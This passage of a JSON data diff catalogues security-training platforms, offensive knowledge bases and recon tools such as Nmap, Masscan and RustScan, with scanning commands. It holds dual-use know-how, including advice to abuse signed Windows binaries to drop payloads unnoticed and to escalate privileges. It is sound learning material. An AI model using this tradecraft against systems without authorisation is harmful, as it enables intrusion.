+          "detail": "Capture local.txt and proof.txt and submit them on the dashboard; hints and walkthroughs are available on Practice."
+        }
+      ],
+      "workflow": [
+        "Enumerate methodically; PG boxes reward thorough service enumeration over clever exploits.",
+        "Get a foothold, grab local.txt, then escalate for proof.txt.",
+        "Avoid Metasploit on boxes you are using as OSCP prep to respect exam constraints.",
+        "Use official walkthroughs only after solving, to refine methodology."
+      ],
+      "tips": [
+        "Practice boxes are tagged by author and rating; OffSec-authored ones most resemble the exam.",
+        "The exam restricts automated tools; practise the manual path on PG to build the right habits.",
+        "Keep a disciplined notes/screenshot workflow - it is the same skill the OSCP report needs."
+      ],
+      "paths": [
+        {
+          "name": "Proving Grounds",
+          "url": "https://www.offsec.com/labs/",
+          "covers": [
+            "linux-privesc",
+            "windows-privesc",
+            "active-directory",
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pwn-college",
+      "name": "pwn.college",
+      "url": "https://pwn.college",
+      "icon": "lucide:graduation-cap",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Free and open; produced by Arizona State University.",
+      "summary": "A free, university-grade curriculum for binary exploitation and low-level security. Structured 'dojos' and modules take you from assembly and shellcode through heap exploitation, kernel and more, with hundreds of graded challenges.",
+      "best_for": [
+        "pwn",
+        "reverse",
+        "linux-privesc",
+        "kernel",
+        "buffer-overflow",
+        "use-after-free",
+        "format-string"
+      ],
+      "getting_started": [
+        {
+          "title": "Register with an identity",
+          "detail": "Sign up and link the required identity provider to track dojo progress."
+        },
+        {
+          "title": "Start the intro dojo",
+          "detail": "Begin with the foundational modules (program interaction, assembly, memory) before exploitation."
+        },
+        {
+          "title": "Launch a challenge",
+          "detail": "Each challenge gives you a workspace (web VS Code / terminal) with the target binary preloaded."
+        },
+        {
+          "title": "Capture the flag",
+          "detail": "Exploit the binary to read the flag file; submit the flag to mark the challenge solved."
+        }
+      ],
+      "workflow": [
+        "Watch the short lecture for the module, then do its challenges in order.",
+        "Analyse each binary with GDB/pwndbg and understand the intended primitive.",
+        "Write the exploit with pwntools against the provided target.",
+        "Progress dojo by dojo; later modules assume earlier primitives."
+      ],
+      "tips": [
+        "The provided workspace already has the toolchain and the correct libc - develop exploits there to match the target.",
+        "Heap modules are version-specific; match the glibc behaviour the challenge ships.",
+        "It is a full course - treat it as a curriculum, not isolated CTF challenges."
+      ],
+      "paths": [
+        {
+          "name": "Dojos",
+          "url": "https://pwn.college/dojos",
+          "covers": [
+            "pwn",
+            "reverse",
+            "buffer-overflow",
+            "use-after-free",
+            "kernel"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "cryptohack",
+      "name": "CryptoHack",
+      "url": "https://cryptohack.org",
+      "icon": "lucide:lock",
+      "kind": "wargame",
+      "level": "intermediate-advanced",
+      "pricing": "Free.",
+      "summary": "A gamified platform for learning modern cryptography by attacking it: block ciphers, RSA, elliptic curves, Diffie-Hellman and more, through Python-driven challenges. The best place to build practical crypto-attack intuition.",
+      "best_for": [
+        "crypto",
+        "weak-crypto",
+        "blockchain"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create an account to track solves and progress through categories."
+        },
+        {
+          "title": "Start with Introduction/General",
+          "detail": "Early sections teach encodings, XOR and the tooling before the maths-heavy attacks."
+        },
+        {
+          "title": "Use the Python playground",
+          "detail": "Challenges expect you to script solutions (often against a provided network service) in Python with pycryptodome."
+        },
+        {
+          "title": "Submit the flag",
+          "detail": "Flags are crypto{...}; recover them by breaking the scheme and submit to score."
+        }
+      ],
+      "workflow": [
+        "Read the challenge's cryptographic setup and identify the weakness class.",
+        "Prototype the attack in Python; connect to the challenge service with pwntools/sockets when interactive.",
+        "Verify locally against known values before firing at the remote.",
+        "Climb from symmetric to RSA to elliptic-curve sections as concepts build."
+      ],
+      "tips": [
+        "Install pycryptodome and sympy; most solutions are a short script, not manual maths.",
+        "The 'Starter' RSA and ECC sets encode the attacks you will reuse in every crypto CTF.",
+        "Keep a library of your solve scripts - they become reusable attack primitives."
+      ],
+      "paths": [
+        {
+          "name": "Challenge categories",
+          "url": "https://cryptohack.org/challenges/",
+          "covers": [
+            "crypto",
+            "weak-crypto"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "exploit-education",
+      "name": "Exploit Education",
+      "url": "https://exploit.education",
+      "icon": "lucide:microchip",
+      "kind": "vulnerable app",
+      "level": "intermediate-advanced",
+      "pricing": "Free and open source.",
+      "summary": "Downloadable VMs (Phoenix, Nebula, Fusion) teaching memory-corruption and privilege-escalation fundamentals in a controlled, well-documented progression. Phoenix is the modern 32/64-bit successor to Protostar.",
+      "best_for": [
+        "pwn",
+        "buffer-overflow",
+        "format-string",
+        "linux-privesc",
+        "integer-overflow"
+      ],
+      "getting_started": [
+        {
+          "title": "Download a VM",
+          "detail": "Grab the Phoenix (modern) image; Nebula/Fusion cover privesc and advanced exploitation."
+        },
+        {
+          "title": "Boot it isolated",
+          "detail": "Run in VirtualBox/VMware on a host-only network; log in with the documented credentials."
+        },
+        {
+          "title": "Open the challenge binaries",
+          "detail": "Challenges live in a fixed path; each has accompanying source on the website."
+        },
+        {
+          "title": "Exploit locally",
+          "detail": "Each level's goal is to control execution or read a protected value; there is no remote scoreboard."
+        }
+      ],
+      "workflow": [
+        "Read the published source for the level to see the exact bug.",
+        "Reproduce the crash in GDB, then craft the input to control it.",
+        "Build the exploit (shellcode or ret2libc/ROP) matching the VM's architecture.",
+        "Advance from stack to format-string to heap levels."
+      ],
+      "tips": [
+        "Phoenix ships both 32-bit and 64-bit builds - pick the architecture you want to learn.",
+        "The source is provided deliberately; this is about mechanics, not reversing.",
+        "A solid bridge before pwn.college's harder, source-less heap work."
+      ],
+      "paths": [
+        {
+          "name": "Phoenix",
+          "url": "https://exploit.education/phoenix/",
+          "covers": [
+            "pwn",
+            "buffer-overflow",
+            "format-string"
+          ]
+        },
+        {
+          "name": "Nebula",
+          "url": "https://exploit.education/nebula/",
+          "covers": [
+            "linux-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ctftime",
+      "name": "CTFtime",
+      "url": "https://ctftime.org",
+      "icon": "lucide:trophy",
+      "kind": "ctf platform",
+      "level": "all levels",
+      "pricing": "Free.",
+      "summary": "The global index of CTF competitions, teams and rankings. Not a challenge host itself - it is how you find live and upcoming CTFs, read event writeups, and track team performance. Essential for moving from solo practice to competitive, team-based play.",
+      "best_for": [
+        "pwn",
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "Browse upcoming events",
+          "detail": "The calendar lists every registered CTF with format (Jeopardy/Attack-Defense), weight and timing."
+        },
+        {
+          "title": "Create or join a team",
+          "detail": "Register a team profile; weighted CTF points accrue to your team's yearly ranking."
+        },
+        {
+          "title": "Register for an event",
+          "detail": "Each event links to the organiser's own platform where you actually register and play."
+        },
+        {
+          "title": "Read past writeups",
+          "detail": "After an event, writeups are aggregated per task - study them to level up."
+        }
+      ],
+      "workflow": [
+        "Filter the calendar for your timezone and the event weight you can handle.",
+        "Coordinate the team and split categories by strength before start.",
+        "Play on the organiser's platform; use CTFtime only for discovery and scoring context.",
+        "Post/read writeups afterward to convert solves into reusable technique."
+      ],
+      "tips": [
+        "Event 'weight' scales how much a solve affects the global ranking - higher weight means stronger competition.",
+        "Attack-Defense events need infrastructure/service-patching skills, not just solving.",
+        "Build a shared team notes/writeup repo; the compounding knowledge is the real prize."
+      ],
+      "paths": [
+        {
+          "name": "Upcoming events calendar",
+          "url": "https://ctftime.org/event/list/upcoming",
+          "covers": [
+            "pwn",
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        },
+        {
+          "name": "Writeups archive",
+          "url": "https://ctftime.org/writeups",
+          "covers": [
+            "pwn",
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pwnable",
+      "name": "pwnable.kr / pwnable.tw",
+      "url": "https://pwnable.kr",
+      "icon": "lucide:binary",
+      "kind": "wargame",
+      "level": "intermediate-advanced",
+      "pricing": "Free.",
+      "summary": "Two long-standing binary-exploitation wargames. pwnable.kr is approachable and SSH-driven across themed stages; pwnable.tw is harder, remote-service exploitation with modern mitigations. Together they cover the full pwn skill curve.",
+      "best_for": [
+        "pwn",
+        "reverse",
+        "buffer-overflow",
+        "use-after-free",
+        "format-string",
+        "integer-overflow"
+      ],
+      "getting_started": [
+        {
+          "title": "Register (pwnable.tw) / pick a toy (pwnable.kr)",
+          "detail": "pwnable.kr groups challenges into stages (Toddler's Bottle upward); pwnable.tw needs an account to submit flags."
+        },
+        {
+          "title": "Connect to the challenge",
+          "detail": "pwnable.kr levels are SSH logins; pwnable.tw challenges are remote services you reach with nc.",
+          "command": "ssh <level>@pwnable.kr -p2222"
+        },
+        {
+          "title": "Retrieve the binary",
+          "detail": "Copy the challenge binary (and libc, when provided) locally for analysis."
+        },
+        {
+          "title": "Exploit the remote",
+          "detail": "Develop with pwntools locally, then run the exploit against the live service to read the flag."
+        }
+      ],
+      "workflow": [
+        "Fetch the binary and any provided libc; check protections with checksec.",
+        "Reverse the logic and find the vulnerable primitive.",
+        "Build a pwntools exploit; match the remote libc exactly for heap/ret2libc work.",
+        "Fire remotely and submit the recovered flag."
+      ],
+      "tips": [
+        "pwnable.tw gives the exact libc - use it with a known-offset loader so your local and remote offsets match.",
+        "Start on pwnable.kr Toddler's Bottle; graduate to pwnable.tw once ret2libc/ROP is comfortable.",
+        "Automate I/O with pwntools' process/remote switch so one script works locally and remotely."
+      ],
+      "paths": [
+        {
+          "name": "pwnable.kr play",
+          "url": "https://pwnable.kr/play.php",
+          "covers": [
+            "pwn",
+            "reverse",
+            "buffer-overflow"
+          ]
+        },
+        {
+          "name": "pwnable.tw challenges",
+          "url": "https://pwnable.tw/challenge/",
+          "covers": [
+            "pwn",
+            "use-after-free",
+            "format-string"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "btlo",
+      "name": "Blue Team Labs Online",
+      "url": "https://blueteamlabs.online",
+      "icon": "lucide:shield",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Free challenges; subscription (Pro) for investigation labs and the full catalogue.",
+      "summary": "Defensive challenges and multi-stage investigations covering DFIR, SIEM, threat intel, malware analysis and phishing. Browser-based labs and downloadable challenges graded by submitted answers.",
+      "best_for": [
+        "forensics",
+        "network",
+        "email",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "Register",
+          "detail": "Create an account; free 'Challenges' are question-and-answer, Pro adds hands-on 'Investigations'."
+        },
+        {
+          "title": "Pick Challenge or Investigation",
+          "detail": "Challenges give artifacts and questions; Investigations provision a full browser machine with tooling."
+        },
+        {
+          "title": "Work the evidence",
+          "detail": "Analyse the provided logs/PCAP/memory/samples with the appropriate tools."
+        },
+        {
+          "title": "Submit graded answers",
+          "detail": "Each question is scored; retries may cost points, so verify before submitting."
+        }
+      ],
+      "workflow": [
+        "Scope the scenario and the questions before diving into artifacts.",
+        "Use the right analysis tool per evidence type and build a timeline.",
+        "Corroborate findings across sources before answering.",
+        "Document the investigation as you would a real IR report."
+      ],
+      "tips": [
+        "Answers may be case/format sensitive and retries can reduce your score - double-check.",
+        "Investigations (Pro) are closer to real IR than the Q&A challenges.",
+        "Complements CyberDefenders and LetsDefend for a rounded blue-team rotation."
+      ],
+      "paths": [
+        {
+          "name": "Challenges and Investigations",
+          "url": "https://blueteamlabs.online/home/challenges",
+          "covers": [
+            "forensics",
+            "network",
+            "email"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulnerability-lab",
+      "name": "Vulnerability-Lab",
+      "url": "https://www.vulnerability-lab.com",
+      "icon": "lucide:shield-alert",
+      "kind": "research & advisories",
+      "level": "intermediate-advanced",
+      "pricing": "Free to read; operated by Evolution Security GmbH as a research/advisory and coordination platform.",
+      "summary": "Not a practice range but a vulnerability-research and responsible-disclosure platform: a public advisory database with PoCs, a researcher community and ranking, bug-bounty program listings, and submission/coordination for new findings. Use it as a source of real-world advisories and disclosure practice.",
+      "best_for": [
+        "web",
+        "rce",
+        "info-disclosure",
+        "supply-chain",
+        "auth-bypass"
+      ],
+      "getting_started": [
+        {
+          "title": "Browse the advisory categories",
+          "detail": "Advisories are sorted into Web-Application, Mobile, Remote, Local, Vendor and Website, each with severity and a PoC."
+        },
+        {
+          "title": "Read PoCs and reports",
+          "detail": "Open individual advisories to study the vulnerability type, affected product and proof of concept."
+        },
+        {
+          "title": "Register to participate",
+          "detail": "Create an account to submit findings and appear in the researcher ranking."
+        },
+        {
+          "title": "Use the bug-bounty list / submit",
+          "detail": "The Bug Bounty List points to programs; the Submit flow coordinates responsible disclosure of your own findings."
+        }
+      ],
+      "workflow": [
+        "Treat it as a corpus: pick a product/bug class and read its advisories to learn real exploitation patterns.",
+        "Reproduce a chosen advisory in your own isolated lab (e.g. via Vulhub or a local install) rather than against live targets.",
+        "For original research, follow the submission/coordination process and the bounty list for authorised scope.",
+        "Cross-reference advisories with CVE IDs to connect them to CVEDeck entries."
+      ],
+      "tips": [
+        "This is a disclosure/advisory site, not a sandbox - never test techniques against third-party live systems listed here without authorisation.",
+        "PoCs are real; validate them only in environments you own.",
+        "Good for studying how advisories and responsible disclosure are actually written."
+      ],
+      "paths": [
+        {
+          "name": "Advisory database (Web-Application)",
+          "url": "https://www.vulnerability-lab.com/show.php?cat=webapp",
+          "covers": [
+            "web",
+            "rce",
+            "info-disclosure"
+          ]
+        },
+        {
+          "name": "Bug bounty program list",
+          "url": "https://www.vulnerability-lab.com/list-of-bug-bounty-programs.php",
+          "covers": [
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hacking-lab",
+      "name": "Hacking-Lab (CyberLab Cyber Range)",
+      "url": "https://hacking-lab.com",
+      "icon": "lucide:school",
+      "kind": "practice range",
+      "level": "all levels",
+      "pricing": "Free practice challenges and public events; paid team/enterprise cyber-range training via Compass Security.",
+      "summary": "Interpreting the user's 'cyberlab' as Hacking-Lab, the web-based Cyber Range from Compass Security. It offers browser-accessible challenges (web, crypto, forensics, reverse engineering) with a flag-submission scoreboard, plus hosted CTF events and attack/defense exercises - no local VPN needed for the free practice.",
+      "best_for": [
+        "web",
+        "crypto",
+        "forensics",
+        "reverse",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "Create an account",
+          "detail": "Register on hacking-lab.com; free practice challenges are available immediately."
+        },
+        {
+          "title": "Open the practice catalogue",
+          "detail": "Pick a free challenge or launch a personal lab; a browser shell gives you a terminal when needed."
+        },
+        {
+          "title": "Solve and submit flags",
+          "detail": "Work the challenge in-browser and submit the flag to score and track completion."
+        },
+        {
+          "title": "Join CTF events",
+          "detail": "Competitions have their own challenges, dynamic scoring and separate leaderboards; opt into the public leaderboard or stay private."
+        }
+      ],
+      "workflow": [
+        "Choose a free challenge by topic and read its brief.",
+        "Use the provided browser lab/shell or your own tooling against the target.",
+        "Submit flags to progress; points and completion are tracked per account.",
+        "Enter hosted CTF events for timed, competitive practice."
+      ],
+      "tips": [
+        "The free practice catalogue is browser-based, so no VPN/LiveCD is required to start.",
+        "CTF-event results are kept separate from free-practice progress.",
+        "Note: other products are also called 'CyberLab'; this entry is the well-known Compass Security Hacking-Lab Cyber Range, the best-supported match."
+      ],
+      "paths": [
+        {
+          "name": "Free practice challenges",
+          "url": "https://hacking-lab.com/training/practice/",
+          "covers": [
+            "web",
+            "crypto",
+            "forensics",
+            "reverse"
+          ]
+        },
+        {
+          "name": "CTF events",
+          "url": "https://hacking-lab.com/ctf/",
+          "covers": [
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hacktricks",
+      "name": "HackTricks",
+      "url": "https://book.hacktricks.wiki",
+      "icon": "lucide:book-open",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "Free and open.",
+      "summary": "The de-facto offensive-security playbook: exhaustive, method-oriented notes for pentesting every service, platform and privilege-escalation path. Organised the way an engagement flows, from port to pwn.",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "active-directory",
+        "web",
+        "cloud",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "Bookmark the two trees",
+          "detail": "HackTricks (pentest methodology) and the Cloud book are separate; know which you need."
+        },
+        {
+          "title": "Navigate by port/service",
+          "detail": "When you find an open port, open its HackTricks page for the full enumeration/exploitation checklist."
+        },
+        {
+          "title": "Follow privesc checklists",
+          "detail": "The Linux and Windows local-privesc pages are step-by-step checklists to run top to bottom."
+        }
+      ],
+      "workflow": [
+        "Map scan results to the matching service page and work its checklist.",
+        "Use it as a reference during a box, not as a tutorial to read cover to cover.",
+        "Cross-check commands against the current tool versions - the wiki moves fast.",
+        "Pair with PayloadsAllTheThings for ready-to-paste payloads."
+      ],
+      "tips": [
+        "Content mirrors change; the canonical home is book.hacktricks.wiki.",
+        "The Windows local-privesc and AD pages are among the most complete checklists available.",
+        "Treat it as hints, not gospel - verify each technique applies to your target's version."
+      ],
+      "paths": [
+        {
+          "name": "HackTricks (pentesting)",
+          "url": "https://book.hacktricks.wiki/en/index.html",
+          "covers": [
+            "linux-privesc",
+            "windows-privesc",
+            "active-directory",
+            "web"
+          ]
+        },
+        {
+          "name": "HackTricks Cloud",
+          "url": "https://cloud.hacktricks.wiki/en/index.html",
+          "covers": [
+            "cloud",
+            "containers"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "payloadsallthethings",
+      "name": "PayloadsAllTheThings",
+      "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+      "icon": "lucide:scroll-text",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "Free and open source.",
+      "summary": "A curated repository of payloads and bypasses for every common web and injection vulnerability, plus methodology notes. The go-to copy-paste arsenal when you have identified a bug class and need working payloads.",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "ssti",
+        "xxe",
+        "command-injection",
+        "ssrf",
+        "file-upload"
+      ],
+      "getting_started": [
+        {
+          "title": "Clone or browse on GitHub",
+          "detail": "Each vulnerability class has its own directory with a README of payloads and techniques."
+        },
+        {
+          "title": "Find your bug-class folder",
+          "detail": "Open e.g. 'SQL Injection' or 'Server Side Template Injection' for curated payloads and WAF bypasses."
+        },
+        {
+          "title": "Adapt the payload",
+          "detail": "Payloads are starting points; tailor encoding/context to the target before firing."
+        }
+      ],
+      "workflow": [
+        "Identify the bug class, open the matching folder.",
+        "Pick payloads matching the backend/engine (e.g. the right SSTI engine, the right DB for SQLi).",
+        "Iterate payloads through Burp Repeater, adjusting for filters.",
+        "Keep your own fork with target-specific notes."
+      ],
+      "tips": [
+        "Pick payloads matched to the exact technology - a Jinja2 SSTI payload won't fire on Twig.",
+        "The WAF-bypass sections are gold when a naive payload is blocked.",
+        "Great complement to PortSwigger theory and HackTricks methodology."
+      ],
+      "paths": [
+        {
+          "name": "Repository",
+          "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+          "covers": [
+            "sqli",
+            "xss",
+            "ssti",
+            "xxe",
+            "command-injection",
+            "ssrf"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "gtfobins",
+      "name": "GTFOBins",
+      "url": "https://gtfobins.github.io",
+      "icon": "lucide:shell",
+      "kind": "knowledge base",
+      "level": "intermediate-advanced",
+      "pricing": "Free and open source.",
+      "summary": "A searchable list of Unix binaries that can be abused to bypass local security restrictions - break out of restricted shells, escalate via sudo/SUID, and read/write files. Essential during Linux privilege escalation.",
+      "best_for": [
+        "linux-privesc",
+        "privesc",
+        "sandbox-escape"
+      ],
+      "getting_started": [
+        {
+          "title": "Find your binary",
+          "detail": "Search the site for a binary you can run (via sudo, SUID, or a restricted shell)."
+        },
+        {
+          "title": "Pick the abuse function",
+          "detail": "Filter by function: Shell, Sudo, SUID, File read/write, Command, etc."
+        },
+        {
+          "title": "Apply the one-liner",
+          "detail": "Copy the exact invocation for the context (e.g. the sudo variant) and run it on the target."
+        }
+      ],
+      "workflow": [
+        "Enumerate sudo rights (sudo -l) and SUID binaries on the target.",
+        "Look each candidate up in GTFOBins for an escalation primitive.",
+        "Use the matching function (Sudo/SUID) one-liner to get a shell or read protected files.",
+        "Chain with LinPEAS output to spot the exploitable binary quickly."
+      ],
+      "tips": [
+        "Match the function to how you can invoke the binary - the sudo and SUID payloads differ.",
+        "Not every listed binary is present/privileged on your target; confirm first.",
+        "The LOLBAS project is the Windows equivalent."
+      ],
+      "paths": [
+        {
+          "name": "GTFOBins",
+          "url": "https://gtfobins.github.io/",
+          "covers": [
+            "linux-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lolbas",
+      "name": "LOLBAS",
+      "url": "https://lolbas-project.github.io",
+      "icon": "lucide:terminal-square",
+      "kind": "knowledge base",
+      "level": "intermediate-advanced",
+      "pricing": "Free and open source.",
+      "summary": "Living Off The Land Binaries, Scripts and Libraries: catalogues signed Windows binaries that can be abused for download, execution, bypass and persistence. The Windows counterpart to GTFOBins, central to evasion and post-exploitation.",
+      "best_for": [
+        "windows-privesc",
+        "privesc",
+        "sandbox-escape"
+      ],
+      "getting_started": [
+        {
+          "title": "Search by binary or function",
+          "detail": "Look up a native Windows binary (e.g. certutil, mshta) or filter by Execute/Download/AWL-bypass."
+        },
+        {
+          "title": "Read the abuse command",
+          "detail": "Each entry gives the exact command line and the ATT&CK technique it maps to."
+        },
+        {
+          "title": "Use it on-target",
+          "detail": "Prefer these signed binaries to drop/execute payloads while blending into normal activity."
+        }
+      ],
+      "workflow": [
+        "Decide the action needed (download, execute, bypass application allow-listing).",
+        "Find a LOLBin that provides it and is present on the target Windows build.",
+        "Run the documented command; note the mapped ATT&CK technique for reporting.",
+        "Combine with living-off-the-land tradecraft to reduce footprint."
+      ],
+      "tips": [
+        "Entries map to MITRE ATT&CK - use that linkage in red-team reports.",
+        "Availability varies by Windows version; verify the binary exists on target.",
+        "Detection teams use the same list - expect these to be monitored."
+      ],
+      "paths": [
+        {
+          "name": "LOLBAS",
+          "url": "https://lolbas-project.github.io/",
+          "covers": [
+            "windows-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "mitre-attack",
+      "name": "MITRE ATT&CK",
+      "url": "https://attack.mitre.org",
+      "icon": "lucide:network",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "Free.",
+      "summary": "A globally-used knowledge base of adversary tactics and techniques organised into a matrix (Enterprise, Mobile, ICS). Use it to name, navigate and map techniques, plan red-team coverage, and structure detections.",
+      "best_for": [
+        "windows-privesc",
+        "active-directory",
+        "network",
+        "ics-scada",
+        "mobile-android",
+        "cloud"
+      ],
+      "getting_started": [
+        {
+          "title": "Learn the structure",
+          "detail": "Tactics are the 'why' (columns: Initial Access -> Impact); Techniques/sub-techniques are the 'how' (cells)."
+        },
+        {
+          "title": "Browse the matrix",
+          "detail": "Start from the Enterprise matrix and drill into a tactic column to see its techniques."
+        },
+        {
+          "title": "Open a technique page",
+          "detail": "Each technique (e.g. Txxxx) lists procedures, detections and mitigations."
+        },
+        {
+          "title": "Use the Navigator",
+          "detail": "ATT&CK Navigator lets you build/colour layers to map coverage or an adversary's TTPs."
+        }
+      ],
+      "workflow": [
+        "Map a procedure you performed/observed to a technique ID.",
+        "Use technique pages to pivot between offense (procedures) and defense (detections/mitigations).",
+        "Build a Navigator layer to track red-team coverage or threat-group emulation.",
+        "Reference technique IDs in reports so offense and defense speak the same language."
+      ],
+      "tips": [
+        "Always cite the sub-technique when one exists - it is more precise than the parent.",
+        "Use Navigator layers to compare an APT group's known TTPs against your detections.",
+        "LOLBAS/GTFOBins entries link to ATT&CK techniques - use that to structure findings."
+      ],
+      "paths": [
+        {
+          "name": "Enterprise matrix",
+          "url": "https://attack.mitre.org/matrices/enterprise/",
+          "covers": [
+            "windows-privesc",
+            "active-directory",
+            "network"
+          ]
+        },
+        {
+          "name": "ATT&CK Navigator",
+          "url": "https://mitre-attack.github.io/attack-navigator/",
+          "covers": [
+            "network",
+            "cloud"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "owasp-wstg",
+      "name": "OWASP WSTG",
+      "url": "https://owasp.org/www-project-web-security-testing-guide/",
+      "icon": "si:owasp",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "Free and open source.",
+      "summary": "The OWASP Web Security Testing Guide: a structured methodology and test-case catalogue for assessing web applications. Gives every test a stable ID (WSTG-xxxx) so assessments are repeatable and reportable.",
+      "best_for": [
+        "web",
+        "auth-bypass",
+        "idor",
+        "sqli",
+        "xss",
+        "info-disclosure"
+      ],
+      "getting_started": [
+        {
+          "title": "Read the methodology",
+          "detail": "WSTG defines phases from information gathering through to client-side testing."
+        },
+        {
+          "title": "Use test IDs as a checklist",
+          "detail": "Each test (e.g. identity management, authentication, input validation) has a stable WSTG ID and procedure."
+        },
+        {
+          "title": "Follow the per-test steps",
+          "detail": "Each test page lists objective, how-to and tooling - run them against your target systematically."
+        }
+      ],
+      "workflow": [
+        "Structure an assessment around the WSTG phases to avoid gaps.",
+        "Execute each relevant test case and record the WSTG ID with your finding.",
+        "Map findings to remediation guidance for the report.",
+        "Combine with PortSwigger (technique) and PayloadsAllTheThings (payloads)."
+      ],
+      "tips": [
+        "Citing WSTG IDs makes reports auditable and comparable across engagements.",
+        "Use it as coverage insurance - it catches tests ad-hoc hacking skips.",
+        "The stable/latest version is on the OWASP project page; use the current release."
+      ],
+      "paths": [
+        {
+          "name": "WSTG latest",
+          "url": "https://owasp.org/www-project-web-security-testing-guide/stable/",
+          "covers": [
+            "web",
+            "auth-bypass",
+            "idor",
+            "info-disclosure"
+          ]
+        }
+      ]
+    }
+  ],
+  "tools": [
+    {
+      "id": "nmap",
+      "name": "Nmap",
+      "url": "https://nmap.org",
+      "icon": "lucide:radar",
+      "category": "recon",
+      "summary": "The standard network port scanner and service/version detector, with a scripting engine (NSE) for lightweight enumeration and vuln checks.",
+      "install": "Arch: `sudo pacman -S nmap`. Kali/Debian: `sudo apt install nmap`.",
+      "basics": [
+        {
+          "title": "Quick default scan",
+          "command": "nmap <target>"
+        },
+        {
+          "title": "Full TCP port scan",
+          "command": "nmap -p- --min-rate 1000 -T4 <target>",
+          "note": "Discover all 65535 TCP ports first, then enumerate the open ones."
+        },
+        {
+          "title": "Service/version + default scripts on found ports",
+          "command": "nmap -sC -sV -p22,80,443 <target>"
+        },
+        {
+          "title": "Aggressive (OS, version, scripts, traceroute)",
+          "command": "nmap -A <target>"
+        },
+        {
+          "title": "UDP scan (top ports)",
+          "command": "sudo nmap -sU --top-ports 100 <target>"
+        },
+        {
+          "title": "Ping sweep / host discovery",
+          "command": "nmap -sn 192.168.56.0/24"
+        },
+        {
+          "title": "Run an NSE category",
+          "command": "nmap --script vuln <target>"
+        },
+        {
+          "title": "Save all output formats",
+          "command": "nmap -sCV -oA scan <target>",
+          "note": "-oA writes .nmap, .gnmap and .xml at once."
+        },
+        {
+          "title": "Skip host discovery (treat as up)",
+          "command": "nmap -Pn <target>",
+          "note": "Use when ICMP is filtered but the host is known up."
+        }
+      ],
+      "interfacing": "Chain scans by parsing the greppable (-oG) or XML (-oX) output; feed XML to other tools or to searchsploit. NSE scripts live under /usr/share/nmap/scripts with categories (auth, vuln, discovery). Use --script-args for parameters. The XML output drives reporting tools and can be imported into Metasploit's db.",
+      "docs": [
+        {
+          "name": "Nmap reference guide",
+          "url": "https://nmap.org/book/man.html"
+        },
+        {
+          "name": "NSE documentation",
+          "url": "https://nmap.org/book/nse.html"
+        }
+      ]
+    },
+    {
+      "id": "masscan",
+      "name": "Masscan",
+      "url": "https://github.com/robertdavidgraham/masscan",
+      "icon": "lucide:radar",
+      "category": "recon",
+      "summary": "An asynchronous, internet-scale TCP port scanner that trades Nmap's depth for raw speed across huge address ranges.",
+      "install": "Arch: `sudo pacman -S masscan`. Kali/Debian: `sudo apt install masscan`.",
+      "basics": [
+        {
+          "title": "Scan a range fast",
+          "command": "sudo masscan 10.0.0.0/8 -p80,443 --rate 10000"
+        },
+        {
+          "title": "All ports on one host",
+          "command": "sudo masscan <target> -p0-65535 --rate 5000"
+        },
+        {
+          "title": "Output to list for Nmap handoff",
+          "command": "sudo masscan <target> -p0-65535 --rate 1000 -oL ports.txt"
+        },
+        {
+          "title": "Exclude addresses",
+          "command": "sudo masscan 10.0.0.0/8 -p443 --excludefile exclude.txt"
+        },
+        {
+          "title": "Banner grab (limited)",
+          "command": "sudo masscan <target> -p80 --banners"
+        }
+      ],
+      "interfacing": "Typical pattern: masscan finds open ports at speed, then pipe those ports into Nmap -sCV for detailed enumeration. Requires root/CAP_NET_RAW. Tune --rate carefully - too high will drop results or disrupt networks. Reads targets from --range or files.",
+      "docs": [
+        {
+          "name": "README / usage",
+          "url": "https://github.com/robertdavidgraham/masscan"
+        }
+      ]
+    },
+    {
+      "id": "rustscan",
+      "name": "RustScan",
+      "url": "https://github.com/RustScan/RustScan",
+      "icon": "si:rust",
+      "category": "recon",
+      "summary": "A very fast port scanner that finds open ports in seconds and then automatically pipes them into Nmap for service enumeration.",
+      "install": "Arch: `sudo pacman -S rustscan` (also available as a Docker image and cargo install).",
+      "basics": [
+        {
+          "title": "Scan and auto-run Nmap",
+          "command": "rustscan -a <target> -- -sCV"
+        },
+        {
+          "title": "All ports, higher batch size",
+          "command": "rustscan -a <target> -b 2000 --range 1-65535"
+        },
+        {
+          "title": "Multiple hosts",
+          "command": "rustscan -a 10.10.10.1,10.10.10.2"
+        },
+        {
+          "title": "Pass flags through to Nmap",
+          "command": "rustscan -a <target> -- -A -oA scan"
+        }
+      ],
